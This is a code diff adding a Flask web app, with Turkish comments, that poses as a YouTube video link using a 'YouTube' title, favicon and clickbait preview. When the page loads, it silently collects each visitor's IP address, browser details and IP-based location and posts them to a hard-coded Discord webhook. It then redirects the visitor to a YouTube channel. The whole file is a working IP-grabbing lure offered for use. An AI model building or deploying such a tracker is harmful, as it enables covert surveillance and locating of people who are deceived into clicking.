@@ -1,0 +1,64 @@
+from flask import Flask, request, render_template_string, redirect
+import requests
+
+app = Flask(__name__)
+
+WEBHOOK_URL = "https://discord.com/api/webhooks/1526653046371647488/IAvGWMFKBzqAasFexSsIsGAeYOY7Pj3vmeehdWyta_AuHH63ZUeJUqfEVGWGmbf2UF4w"
+
+
+REDIRECT_URL = "https://youtube.com/@edghost0?si=5ZtZIXzjAfI9xOyu"
+
+def get_location(ip):
+    try:
+        # IP üzerinden konum çekme (İzin istemez!)
+        geo = requests.get(f"http://ip-api.com/json/{ip}").json()
+        if geo['status'] == 'success':
+            return f"{geo['city']}, {geo['country']}"
+        return "Bilinmiyor"
+    except:
+        return "Alınamadı"
+
+HTML_CONTENT = """
+<!DOCTYPE html>
+<html>
+<head>
+    <title>YouTube</title>
+    <link rel="shortcut icon" href="https://www.youtube.com/favicon.ico">
+    <meta property="og:title" content="İnanılmaz Video! Mutlaka İzle">
+    <meta property="og:description" content="Kanka şu videodaki olaya bak, şok olacaksın!">
+    <meta property="og:image" content="https://i.ytimg.com/vi/dQw4w9WgXcQ/maxresdefault.jpg">
+</head>
+<body onload="fetch('/log'); window.location.href='{{redirect_url}}';">
+    <h1 style="text-align:center; margin-top:20%;">Yükleniyor...</h1>
+</body>
+</html>
+"""
+
+@app.route('/')
+def index():
+    return render_template_string(HTML_CONTENT, redirect_url=REDIRECT_URL)
+
+@app.route('/log')
+def log_data():
+    user_ip = request.remote_addr
+    ua = request.headers.get('User-Agent')
+    location = get_location(user_ip)
+    
+    # Discord'a gönderilecek detaylı rapor
+    message = {
+        "embeds": [{
+            "title": "🎯 Yeni Bir Erişim!",
+            "color": 16711680,
+            "fields": [
+                {"name": "IP Adresi", "value": str(user_ip), "inline": True},
+                {"name": "Konum", "value": str(location), "inline": True},
+                {"name": "Cihaz/Tarayıcı", "value": str(ua), "inline": False}
+            ]
+        }]
+    }
+    requests.post(WEBHOOK_URL, json=message)
+    return "OK"
+
+if __name__ == '__main__':
+    # Kod başladığında otomatik 5000 portunda çalışır
+    app.run(host='0.0.0.0', port=5000)
